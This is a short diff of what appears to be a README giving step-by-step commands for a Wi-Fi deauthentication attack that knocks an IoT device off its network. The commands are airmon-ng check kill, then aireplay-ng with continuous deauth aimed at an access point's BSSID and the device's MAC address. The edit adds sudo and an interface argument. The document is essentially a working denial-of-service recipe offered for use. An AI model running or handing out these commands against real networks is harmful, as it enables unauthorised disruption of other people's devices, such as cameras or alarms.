@@ -13,10 +13,10 @@ One Way to disable an iot device is by disconnecting it from the network. If it 
 # How to Attack
 
 1. kill all other processes which currently use your wlan adapter.
-	`airmon-ng check kill`
+	`sudo airmon-ng check kill`
 
 2. start the wlan deauthentication attack
-	`aireplay-ng -0 0 -a [MAC-WLAN (BSSID)] -c [MAC iot-device] `
+	`sudo aireplay-ng [WLAN Interface] -0 0 -a [MAC-WLAN (BSSID)] -c [MAC iot-device] `
 
 the iot device  is now blocked. You can stop the attack with strg-c
 
